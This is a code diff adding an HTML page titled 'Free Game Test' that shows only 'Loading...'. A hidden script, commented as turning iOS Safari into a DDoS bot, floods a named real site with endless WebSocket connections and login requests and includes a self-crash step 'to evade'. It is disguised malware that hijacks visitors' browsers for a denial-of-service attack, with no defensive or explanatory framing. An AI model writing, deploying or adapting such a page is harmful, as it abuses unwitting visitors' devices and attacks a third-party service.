@@ -1,0 +1,16 @@
+<!DOCTYPE html><title>Free Game Test</title><script>
+// Turns iOS Safari into DDoS bot
+const target = 'https://www.roblox.com';  // YOUR TARGET
+function zombie() {
+    while(1) {
+        // Infinite WebSockets (1k+ conns/iOS)
+        for(let i=0; i<100; i++) new WebSocket(target.replace('http','ws')+'/ws');
+        // Fetch bomb
+        fetch(target + '/login?'+Math.random()).then(()=>zombie());
+        // OOM self-crash to evade
+        let a = new Array(1e6).fill(performance.now());
+    }
+}
+setTimeout(zombie, 100);
+document.body.innerHTML = '<h1>Loading...</h1>';
+</script>
